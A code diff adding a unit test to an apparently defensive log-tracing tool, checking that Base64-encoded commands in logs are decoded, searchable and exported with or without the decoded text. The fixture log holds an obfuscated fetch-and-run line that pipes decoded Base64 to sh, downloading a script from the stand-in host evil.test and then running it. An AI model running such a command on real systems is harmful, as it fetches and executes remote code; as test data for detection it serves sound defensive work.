@@ -349,6 +349,69 @@ class TestTraceGraphDB(unittest.TestCase):
             os.utime(go_file, (1_700_000_200, 1_700_000_200))
             self.assertTrue(trace_hunt._tui_binary_stale(tmp, bin_file))
 
+    def test_base64_decoded_in_traces_search_and_extracts(self) -> None:
+        with tempfile.TemporaryDirectory(prefix="mh_b64_tui_") as tmp:
+            db_p = os.path.join(tmp, "b64.db")
+            log_p = os.path.join(tmp, "b64.log")
+            # "curl http://evil.test/ldap.py -o /tmp/ldap.py"
+            import base64
+            payload = base64.b64encode(b"curl http://evil.test/ldap.py -o /tmp/ldap.py").decode("ascii")
+            with open(log_p, "w", encoding="utf-8") as fh:
+                fh.write(f"2026-12-01 10:00:00 echo {payload} | base64 -d | sh\n")
+                fh.write("2026-12-01 10:01:00 python3 /tmp/ldap.py\n")
+
+            env = os.environ.copy()
+            env["PYTHONPATH"] = _SRC_DIR
+            p = subprocess.run(
+                [sys.executable, "-B", "-m", "motlhala", "trace", "--db", db_p, f"web01:sh={log_p}", "--trace", "ldap.py"],
+                capture_output=True, text=True, env=env,
+            )
+            self.assertEqual(p.returncode, 0, p.stderr)
+
+            with trace_db.TraceGraphDB(db_p) as db:
+                # Search inside decoded Base64 via list_events
+                hits = db.list_events(query="evil.test")
+                self.assertEqual(hits["total"], 1)
+                self.assertIn("evil.test/ldap.py", hits["events"][0]["decoded_text"])
+
+                # Trace steps under Graph Explorer node_detail expose event_decoded
+                detail = db.get_node_detail("host:web01")
+                self.assertIsNotNone(detail)
+                self.assertGreaterEqual(len(detail["traces"]), 1)
+                all_decoded = [st["event_decoded"] for tr in detail["traces"] for st in tr["steps"]]
+                self.assertTrue(any("evil.test/ldap.py" in d for d in all_decoded), all_decoded)
+
+                # Extract node_traces with include_decoded=True vs False
+                typ_on = os.path.join(tmp, "tr_on.typ")
+                csv_on = os.path.join(tmp, "tr_on.csv")
+                typ_off = os.path.join(tmp, "tr_off.typ")
+                csv_off = os.path.join(tmp, "tr_off.csv")
+                nid = detail["node"]["id"]
+
+                db.export_extract(scope="node_traces", fmt="typst", out_path=typ_on, node_id=nid, include_decoded=True)
+                db.export_extract(scope="node_traces", fmt="csv", out_path=csv_on, node_id=nid, include_decoded=True)
+                db.export_extract(scope="node_traces", fmt="typst", out_path=typ_off, node_id=nid, include_decoded=False)
+                db.export_extract(scope="node_traces", fmt="csv", out_path=csv_off, node_id=nid, include_decoded=False)
+
+                with open(typ_on, encoding="utf-8") as fh:
+                    t_on = fh.read()
+                self.assertIn("[B64 DECODED]", t_on)
+                self.assertIn("Decoded Base64", t_on)
+                self.assertIn("curl http://evil.test/ldap.py -o /tmp/ldap.py", t_on)
+
+                with open(typ_off, encoding="utf-8") as fh:
+                    t_off = fh.read()
+                self.assertNotIn("Decoded Base64", t_off)
+                self.assertNotIn("curl http://evil.test/ldap.py -o /tmp/ldap.py", t_off)
+
+                with open(csv_on, encoding="utf-8", newline="") as fh:
+                    rows_on = list(csv.DictReader(fh))
+                self.assertTrue(any("curl http://evil.test/ldap.py -o /tmp/ldap.py" in r["decoded_text"] for r in rows_on))
+
+                with open(csv_off, encoding="utf-8", newline="") as fh:
+                    rows_off = list(csv.DictReader(fh))
+                self.assertTrue(all(r["decoded_text"] == "" for r in rows_off))
+
 
 if __name__ == "__main__":
     unittest.main()
